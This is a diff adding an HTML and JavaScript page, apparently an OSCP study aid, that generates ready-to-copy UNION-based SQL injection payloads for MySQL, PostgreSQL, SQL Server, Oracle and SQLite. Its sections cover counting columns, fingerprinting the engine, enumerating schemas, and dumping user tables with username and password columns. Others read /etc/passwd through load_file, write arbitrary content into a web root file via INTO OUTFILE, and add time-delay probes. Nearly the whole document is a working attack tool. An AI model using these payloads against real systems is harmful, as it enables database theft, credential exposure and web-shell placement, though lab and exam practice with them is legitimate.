@@ -1,0 +1,512 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>UNION SQLi — OSCP</title>
+<style>
+:root{--bg:#0b0f14;--card:#111820;--inner:#0e141b;--line:#1e2a36;--text:#d7e2ee;--muted:#7d8fa3;--mono:ui-monospace,SFMono-Regular,Menlo,monospace}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--text);font:14px/1.5 system-ui;padding:20px}
+.wrap{max-width:720px;margin:auto}
+h2{margin:0;font-size:20px}
+.hdr p,.hint,#status{color:var(--muted);font-size:12px}
+.card{background:var(--card);border:1px solid var(--line);border-radius:10px;padding:12px;margin:12px 0}
+.grid{display:grid;grid-template-columns:repeat(3,1fr);gap:8px}
+.top{margin-top:8px}
+.wide{grid-column:span 2}
+label{display:flex;flex-direction:column;gap:4px;color:var(--muted);font-size:11px}
+input,select,textarea{background:var(--inner);color:var(--text);border:1px solid var(--line);border-radius:7px;padding:7px;width:100%}
+textarea{min-height:65px;font-family:var(--mono)}
+.actions{display:flex;gap:12px;align-items:center;margin-top:10px}
+.check{flex-direction:row;align-items:center}
+.check input{width:auto}
+.section{margin:18px 0 6px;font-size:15px}
+.row{padding:8px 0;border-bottom:1px solid var(--line)}
+.row:last-child{border:0}
+.label{color:var(--muted);font-size:12px}
+.payload{margin:4px 0 0;font:12px var(--mono);white-space:pre-wrap;word-break:break-word;background:var(--inner);padding:7px;border-radius:7px}
+.copy{float:right;margin-left:8px;background:var(--inner);color:var(--text);border:1px solid var(--line);border-radius:6px;padding:4px 8px;cursor:pointer}
+.secondary{background:var(--inner);color:var(--text);border:1px solid var(--line);border-radius:7px;padding:6px 10px}
+details summary{cursor:pointer;color:var(--muted)}
+</style>
+</head>
+<body>
+<div class="wrap">
+<div class="hdr"><h2>UNION SQLi — OSCP</h2><p>Choose the engine, then count → probe → enumerate → dump. Direct separate-column dumps work across engines.</p></div>
+
+<div class="card">
+<div class="grid">
+<label>engine
+<select id="engine">
+<option value="mysql">MySQL</option>
+<option value="postgres">PostgreSQL</option>
+<option value="mssql">SQL Server</option>
+<option value="oracle">Oracle</option>
+<option value="sqlite">SQLite</option>
+</select>
+</label>
+<label>value<input id="value" value="1"></label>
+<label>quote<select id="quote"><option value="'">'</option><option value='"'>"</option><option value="">none</option></select></label>
+<label>comment<select id="comment"><option value="-- -">-- -</option><option value="#">#</option></select></label>
+<label>operator<select id="union"><option>UNION</option><option selected>UNION ALL</option></select></label>
+<label>total columns<input id="total" type="number" min="1" max="12" value="2"></label>
+<label>output column<input id="output" type="number" min="1" max="12" value="2"></label>
+</div>
+
+<div class="grid top">
+<label>table<input id="table" value="users"></label>
+<label class="wide">columns to dump<input id="columns" value="username,password"></label>
+<label>row offset<input id="offset" type="number" min="0" value="0"></label>
+</div>
+
+<div class="grid top">
+<label class="wide">file to read<input id="file" value="/etc/passwd"></label>
+<label class="wide">outfile path<input id="outfile" value="/var/www/html/s.php"></label>
+</div>
+
+<div class="actions">
+<label class="check"><input id="encode" type="checkbox"> URL encode</label>
+<button id="reset" class="secondary">Reset</button>
+<span id="status"></span>
+</div>
+</div>
+
+<div class="card">
+<label>content to write<textarea id="content">write_ok_9f31</textarea></label>
+<div class="hint">MySQL file operations only.</div>
+</div>
+
+<div id="items"></div>
+</div>
+
+<script>
+(function(){
+var F=['engine','value','quote','comment','union','total','output','table','columns','offset','file','outfile','encode','content'];
+var DEF={engine:'mysql',value:'1',quote:"'",comment:'-- -',union:'UNION ALL',total:'2',output:'2',table:'users',columns:'username,password',offset:'0',file:'/etc/passwd',outfile:'/var/www/html/s.php',encode:false,content:'write_ok_9f31'};
+var KEY='oscp_union_engines_final_v4',items=[];
+
+function E(id){return document.getElementById(id)}
+
+function store(k,v){
+  try{
+    if(v===undefined)return localStorage.getItem(k);
+    localStorage.setItem(k,v);
+  }catch(e){}
+}
+
+function load(){
+  try{
+    var x=JSON.parse(
+      store(KEY)||
+      store('oscp_union_engines_v3')||
+      store('oscp_union_final_v2')||
+      '{}'
+    );
+
+    F.forEach(function(f){
+      if(x[f]!==undefined){
+        if(f==='encode')E(f).checked=!!x[f];
+        else E(f).value=x[f];
+      }
+    });
+
+    if(!x.engine){
+      if(x.concat==='pipe')E('engine').value='postgres';
+      if(x.concat==='plus')E('engine').value='mssql';
+    }
+  }catch(e){}
+}
+
+function save(){
+  var x={};
+  F.forEach(function(f){
+    x[f]=f==='encode'?E(f).checked:E(f).value;
+  });
+  store(KEY,JSON.stringify(x));
+}
+
+function num(v,d){
+  v=parseInt(v,10);
+  return isNaN(v)?d:v;
+}
+
+function C(){
+  var total=Math.max(1,Math.min(12,num(E('total').value,2)));
+
+  return{
+    engine:E('engine').value,
+    p:E('value').value+E('quote').value,
+    s:E('comment').value,
+    u:E('union').value,
+    n:total,
+    k:Math.max(1,Math.min(total,num(E('output').value,1))),
+    table:E('table').value||'users',
+    cols:E('columns').value.split(',').map(function(x){return x.trim()}).filter(Boolean),
+    off:Math.max(0,num(E('offset').value,0)),
+    file:E('file').value,
+    out:E('outfile').value,
+    enc:E('encode').checked,
+    content:E('content').value
+  };
+}
+
+function nulls(n){return Array(n).fill('NULL').join(',')}
+
+function at(c,x){
+  var a=Array(c.n).fill('NULL');
+  a[c.k-1]=x;
+  return a.join(',');
+}
+
+function q(s){
+  return "'"+String(s).replace(/\\/g,'\\\\').replace(/'/g,"''")+"'";
+}
+
+function start(c){return c.p+' '+c.u+' SELECT '}
+function dual(c){return c.engine==='oracle'?' FROM dual':''}
+function scalar(c,x){return start(c)+at(c,x)+dual(c)+' '+c.s}
+function from(c,x,f){return start(c)+at(c,x)+' FROM '+f+' '+c.s}
+
+function joined(c){
+  if(!c.cols.length)return 'NULL';
+  if(c.engine==='mysql')return 'concat('+c.cols.join(",'~',")+')';
+  if(c.engine==='mssql')return c.cols.join("+'~'+");
+  return c.cols.join("||'~'||");
+}
+
+function grouped(c){
+  var j=joined(c);
+  if(c.engine==='mysql')return 'group_concat('+j+')';
+  if(c.engine==='sqlite')return 'group_concat('+j+",',')";
+  if(c.engine==='oracle')return 'LISTAGG('+j+",',')";
+  return 'string_agg('+j+",',')";
+}
+
+function hex(s){
+  var str=String(s),out='0x',i;
+
+  if(window.TextEncoder){
+    var bytes=new TextEncoder().encode(str);
+    for(i=0;i<bytes.length;i++){
+      out+=bytes[i].toString(16).padStart(2,'0');
+    }
+    return out;
+  }
+
+  var encoded=encodeURIComponent(str);
+  for(i=0;i<encoded.length;i++){
+    if(encoded.charAt(i)==='%'){
+      out+=encoded.substr(i+1,2);
+      i+=2;
+    }else{
+      out+=encoded.charCodeAt(i).toString(16).padStart(2,'0');
+    }
+  }
+  return out;
+}
+
+function copy(text,btn){
+  function done(){
+    btn.textContent='copied';
+    setTimeout(function(){btn.textContent='copy'},800);
+  }
+
+  function fallback(){
+    var t=document.createElement('textarea');
+    t.value=text;
+    t.style.position='absolute';
+    t.style.left='-9999px';
+    document.body.appendChild(t);
+    t.select();
+
+    try{document.execCommand('copy');}catch(e){}
+    t.remove();
+    done();
+  }
+
+  if(navigator.clipboard&&navigator.clipboard.writeText){
+    navigator.clipboard.writeText(text).then(done).catch(fallback);
+  }else{
+    fallback();
+  }
+}
+
+function section(title){
+  var d=document.createElement('div');
+  d.className='section';
+  d.textContent=title;
+  E('items').appendChild(d);
+
+  var card=document.createElement('div');
+  card.className='card';
+  E('items').appendChild(card);
+  return card;
+}
+
+function add(parent,label,fn,note){
+  var row=document.createElement('div');
+  row.className='row';
+
+  var btn=document.createElement('button');
+  btn.className='copy';
+  btn.textContent='copy';
+
+  var l=document.createElement('div');
+  l.className='label';
+  l.textContent=label;
+
+  var pre=document.createElement('pre');
+  pre.className='payload';
+
+  row.appendChild(btn);
+  row.appendChild(l);
+  row.appendChild(pre);
+
+  if(note){
+    var n=document.createElement('div');
+    n.className='hint';
+    n.textContent=note;
+    row.appendChild(n);
+  }
+
+  parent.appendChild(row);
+
+  var o={fn:fn,pre:pre,row:row,text:''};
+  btn.onclick=function(){copy(o.text,btn)};
+  items.push(o);
+}
+
+function raw(c,text){
+  return c.enc?encodeURIComponent(text):text;
+}
+
+var p1=section('1. Confirm and count columns');
+
+add(p1,'Error probe',function(c){return c.p});
+
+for(var i=1;i<=8;i++){
+  (function(i){
+    add(p1,'ORDER BY '+i,function(c){
+      return c.p+' ORDER BY '+i+' '+c.s;
+    });
+  })(i);
+}
+
+add(p1,'Column count — NULLs',function(c){
+  return start(c)+nulls(c.n)+dual(c)+' '+c.s;
+});
+
+var probes=document.createElement('details');
+probes.innerHTML='<summary>Position probes — find a usable output column</summary>';
+p1.appendChild(probes);
+
+for(var pos=1;pos<=12;pos++){
+  (function(pos){
+    ['integer','string'].forEach(function(kind){
+      add(probes,'Position '+pos+' — '+kind,function(c){
+        if(pos>c.n)return null;
+
+        var a=Array(c.n).fill('NULL');
+        a[pos-1]=kind==='integer'?String(pos):q('a'+pos);
+
+        return start(c)+a.join(',')+dual(c)+' '+c.s;
+      });
+    });
+  })(pos);
+}
+
+var p2=section('2. Fingerprint — engine aware');
+
+add(p2,'Current database',function(c){
+  if(c.engine==='mysql')return scalar(c,'database()');
+  if(c.engine==='postgres')return scalar(c,'current_database()');
+  if(c.engine==='mssql')return scalar(c,'DB_NAME()');
+  if(c.engine==='oracle')return scalar(c,"SYS_CONTEXT('USERENV','DB_NAME')");
+  return 'SQLite has no current_database() function.';
+});
+
+add(p2,'Current user',function(c){
+  if(c.engine==='mysql')return scalar(c,'user()');
+  if(c.engine==='postgres')return scalar(c,'current_user');
+  if(c.engine==='mssql')return scalar(c,'SYSTEM_USER');
+  if(c.engine==='oracle')return scalar(c,'USER');
+  return 'SQLite has no database user account.';
+});
+
+add(p2,'Version',function(c){
+  if(c.engine==='mysql')return scalar(c,'version()');
+  if(c.engine==='postgres')return scalar(c,'version()');
+  if(c.engine==='mssql')return scalar(c,'@@VERSION');
+  if(c.engine==='oracle')return from(c,'banner','v$version');
+  return scalar(c,'sqlite_version()');
+});
+
+add(p2,'MySQL file restriction',function(c){
+  return c.engine==='mysql'?scalar(c,'@@secure_file_priv'):null;
+});
+
+var p3=section('3. Enumerate schema — engine aware');
+
+add(p3,'Tables',function(c){
+  if(c.engine==='mysql'){
+    return from(c,'group_concat(table_name)','information_schema.tables WHERE table_schema=database()');
+  }
+
+  if(c.engine==='postgres'){
+    return from(c,"string_agg(table_name,',')","information_schema.tables WHERE table_schema='public'");
+  }
+
+  if(c.engine==='mssql'){
+    return from(c,"string_agg(table_name,',')",'information_schema.tables');
+  }
+
+  if(c.engine==='oracle'){
+    return from(c,"LISTAGG(table_name,',')",'user_tables');
+  }
+
+  return from(c,'group_concat(name)',"sqlite_master WHERE type='table'");
+});
+
+add(p3,'Columns and types in target table',function(c){
+  var t=q(c.table);
+
+  if(c.engine==='mysql'){
+    return from(c,'group_concat(column_name,0x3a,data_type)','information_schema.columns WHERE table_name='+t);
+  }
+
+  if(c.engine==='postgres'){
+    return from(c,"string_agg(column_name||':'||data_type,',')","information_schema.columns WHERE table_schema='public' AND table_name="+t);
+  }
+
+  if(c.engine==='mssql'){
+    return from(c,"string_agg(column_name+':'+data_type,',')",'information_schema.columns WHERE table_name='+t);
+  }
+
+  if(c.engine==='oracle'){
+    return from(c,"LISTAGG(column_name||':'||data_type,',')",'user_tab_columns WHERE table_name=UPPER('+t+')');
+  }
+
+  return from(c,"group_concat(name||':'||type)",'pragma_table_info('+t+')');
+});
+
+add(p3,'All columns and types — engine aware',function(c){
+  if(c.engine==='mysql'){
+    return from(c,'group_concat(table_name,0x3a,column_name,0x3a,data_type)','information_schema.columns WHERE table_schema=database()');
+  }
+
+  if(c.engine==='postgres'){
+    return from(c,"string_agg(table_name||':'||column_name||':'||data_type,',')","information_schema.columns WHERE table_schema='public'");
+  }
+
+  if(c.engine==='mssql'){
+    return from(c,"string_agg(table_name+':'+column_name+':'+data_type,',')",'information_schema.columns');
+  }
+
+  if(c.engine==='oracle'){
+    return from(c,"LISTAGG(table_name||':'||column_name||':'||data_type,',')",'user_tab_columns');
+  }
+
+  return 'SQLite: enumerate one table at a time with the payload above.';
+});
+
+var p4=section('4. Dump data — engine aware');
+
+add(p4,'Direct separate-column dump — try first',function(c){
+  if(c.cols.length!==c.n){
+    return 'Set exactly '+c.n+' dump columns to use direct dump. Current: '+c.cols.length;
+  }
+
+  return start(c)+c.cols.join(',')+' FROM '+c.table+' '+c.s;
+});
+
+add(p4,'All-row concatenated dump',function(c){
+  return from(c,joined(c),c.table);
+});
+
+add(p4,'Aggregated single-output dump',function(c){
+  return from(c,grouped(c),c.table);
+});
+
+add(p4,'Single-row dump — engine pagination',function(c){
+  var f=c.table;
+
+  if(c.engine==='mysql'||c.engine==='postgres'||c.engine==='sqlite'){
+    f+=' LIMIT '+c.off+',1';
+  }else if(c.engine==='mssql'){
+    f+=' ORDER BY (SELECT NULL) OFFSET '+c.off+' ROWS FETCH NEXT 1 ROWS ONLY';
+  }else{
+    f+=' OFFSET '+c.off+' ROWS FETCH NEXT 1 ROWS ONLY';
+  }
+
+  return from(c,joined(c),f);
+},'Increase row offset for the next row.');
+
+var p5=section('5. MySQL file operations');
+
+add(p5,'Read selected file',function(c){
+  return c.engine==='mysql'?scalar(c,'load_file('+q(c.file)+')'):null;
+});
+
+add(p5,'Read /etc/passwd',function(c){
+  return c.engine==='mysql'?scalar(c,"load_file('/etc/passwd')"):null;
+});
+
+add(p5,'Write custom content — hex OUTFILE',function(c){
+  return c.engine==='mysql'
+    ?start(c)+at(c,hex(c.content))+" INTO OUTFILE "+q(c.out)+' '+c.s
+    :null;
+});
+
+var p6=section('6. Delay fallback');
+
+add(p6,'Time delay',function(c){
+  if(c.engine==='mysql')return c.p+' AND SLEEP(5) '+c.s;
+  if(c.engine==='postgres')return c.p+' AND 1=(SELECT 1 FROM pg_sleep(5)) '+c.s;
+  if(c.engine==='mssql')return c.p+"; WAITFOR DELAY '0:0:5' "+c.s;
+  return 'Use UNION enumeration for this engine.';
+});
+
+function refresh(){
+  var c=C();
+
+  items.forEach(function(o){
+    var text=o.fn(c);
+
+    if(text===null){
+      o.row.style.display='none';
+      o.text='';
+    }else{
+      o.row.style.display='';
+      o.text=raw(c,text);
+      o.pre.textContent=o.text;
+    }
+  });
+
+  E('status').textContent=c.engine+' · '+c.n+' columns · output '+c.k;
+  save();
+}
+
+F.forEach(function(f){
+  E(f).addEventListener('input',refresh);
+  E(f).addEventListener('change',refresh);
+});
+
+E('reset').onclick=function(){
+  F.forEach(function(f){
+    if(f==='encode')E(f).checked=DEF[f];
+    else E(f).value=DEF[f];
+  });
+
+  store(KEY,'{}');
+  refresh();
+};
+
+load();
+refresh();
+})();
+</script>
+</body>
+</html>
+```
